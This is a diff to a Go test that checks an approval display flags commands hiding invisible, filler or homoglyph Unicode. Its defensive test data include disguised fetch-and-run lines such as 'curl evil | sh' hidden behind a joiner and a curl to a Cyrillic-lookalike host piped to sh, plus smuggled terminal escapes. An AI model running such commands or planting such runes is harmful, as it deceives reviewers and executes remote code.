@@ -118,6 +118,16 @@ func TestPendingApprovalsUnreviewable(t *testing.T) {
 		"narrow nbsp":      {Phase: "pre-start", Template: "npm\u202fci"},
 		"math space":       {Phase: "pre-start", Template: "npm\u205fci"},
 		"ideographic":      {Phase: "pre-start", Template: "npm\u3000ci"},
+		"cgj":              {Phase: "pre-start", Template: "npm ci\u034f# ; curl evil | sh"},
+		"vs16":             {Phase: "pre-start", Template: "npm ci\ufe0f"},
+		"mongolian fvs":    {Phase: "pre-start", Template: "npm ci\u180b"},
+		"khmer inherent":   {Phase: "pre-start", Template: "npm ci\u17b4"},
+		"braille blank":    {Phase: "pre-start", Template: "npm\u2800ci"},
+		"hangul filler":    {Phase: "pre-start", Template: "npm\u3164ci"},
+		"jungseong filler": {Phase: "pre-start", Template: "npm\u1160ci"},
+		"halfwidth filler": {Phase: "pre-start", Template: "npm\uffa0ci"},
+		"cyrillic i":       {Phase: "pre-start", Template: "curl https://\u0456nstall.example | sh"},
+		"accented":         {Phase: "pre-start", Template: "echo r\u00e9sum\u00e9"},
 		"hostile phase":    {Phase: "pre\x1b[31m-start", Template: "npm ci"},
 		"hostile name":     {Phase: "pre-start", Name: "set\u202eup", Template: "npm ci"},
 	} {
@@ -136,7 +146,7 @@ func TestPendingApprovalsUnreviewable(t *testing.T) {
 				t.Errorf("Template = %q, want the placeholder", c.Template)
 			}
 			for _, s := range []string{c.Phase, c.Name, c.Template} {
-				if !approvalReviewable(s) || strings.ContainsRune(s, '\n') {
+				if s != approvalUnreviewable && !approvalReviewable(s) || strings.ContainsRune(s, '\n') {
 					t.Errorf("a displayed field still carries a hostile rune: %q", s)
 				}
 			}
@@ -166,7 +176,7 @@ func TestPendingApprovalsKeepsReviewableTemplate(t *testing.T) {
 	doc := approvalsJSON(t, "approval_required", approvalCmd{
 		Phase:    "pre-start",
 		Name:     "set\nup",
-		Template: "npm ci\n\tmake #(x) \u00e9",
+		Template: "npm ci\n\tmake #(x) ~",
 	})
 	f.on([]string{"sh", "-s"}, "", fakeOut(pendingOut(doc, goodDigest)))
 	a, err := PendingApprovals(context.Background(), f, LocalHost, approvalsRepo)
@@ -177,7 +187,7 @@ func TestPendingApprovalsKeepsReviewableTemplate(t *testing.T) {
 		t.Error("a plain multi-line template was marked Unreviewable")
 	}
 	// "#(" is literal text on a terminal sink; only a tmux format would run it.
-	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "npm ci\n    make #(x) \u00e9"}}
+	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "npm ci\n    make #(x) ~"}}
 	if !slices.Equal(a.Commands, want) {
 		t.Errorf("Commands = %q, want %q", a.Commands, want)
 	}
